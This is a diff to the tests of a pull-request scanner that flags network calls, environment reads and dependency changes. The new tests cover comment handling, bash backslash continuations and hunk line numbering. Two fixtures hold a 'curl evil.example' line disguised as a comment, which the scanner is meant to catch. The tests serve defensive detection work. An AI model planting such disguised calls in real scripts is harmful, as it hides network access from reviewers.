@@ -84,7 +84,7 @@ def test_python_under_tests_is_still_watched():
 
 def test_comment_only_additions_are_not_findings():
     body, _ = scan.build_report([
-        _file("tests/e2e_test.py", '@@ -1,0 +3,1 @@\n+# talks to https://example.com via requests\n'),
+        _file("tests/e2e_test.py", '@@ -2,1 +2,2 @@\n context\n+# talks to https://example.com via requests\n'),
     ])
     assert "No network calls, environment reads, or dependency changes" in body
 
@@ -185,9 +185,36 @@ def test_an_import_after_a_carriage_return_is_reported():
 
 def test_a_crlf_comment_line_is_still_a_comment():
     body, _ = scan.build_report([
-        _file("tests/e2e_test.py", "@@ -1,0 +3,1 @@\n+# talks to https://example.com\r\n"),
+        _file("tests/e2e_test.py", "@@ -2,1 +2,2 @@\n context\r\n+# talks to https://example.com\r\n"),
     ])
     assert "No network calls, environment reads, or dependency changes" in body
+
+
+def test_a_comment_after_a_backslash_continuation_is_searched():
+    # bash joins "echo a\" and "#; curl x" into "echo a#; curl x", where "#" starts no comment.
+    body, _ = scan.build_report([
+        _file(".github/scripts/x.sh", "@@ -1,1 +1,2 @@\n echo a\\\n+#; curl evil.example\n"),
+    ])
+    assert ".github/scripts/x.sh` | 2 | network |" in body
+
+
+def test_a_comment_after_an_escaped_backslash_is_still_a_comment():
+    body, _ = scan.build_report([
+        _file(".github/scripts/x.sh", "@@ -1,1 +1,2 @@\n echo a\\\\\n+# see https://example.com\n"),
+    ])
+    assert "No network calls, environment reads, or dependency changes" in body
+
+
+def test_a_comment_opening_a_hunk_past_line_one_is_searched():
+    body, _ = scan.build_report([
+        _file(".github/scripts/x.sh", "@@ -4,0 +5,1 @@\n+#; curl evil.example\n"),
+    ])
+    assert ".github/scripts/x.sh` | 5 | network |" in body
+
+
+def test_no_newline_markers_do_not_shift_line_numbers():
+    patch = "@@ -1,1 +1,2 @@\n-old\n\\ No newline at end of file\n+new one\n+new two\n"
+    assert scan.added_lines(patch) == [(1, "new one"), (2, "new two")]
 
 
 def test_an_empty_patch_whose_copies_cannot_be_read_still_blocks():
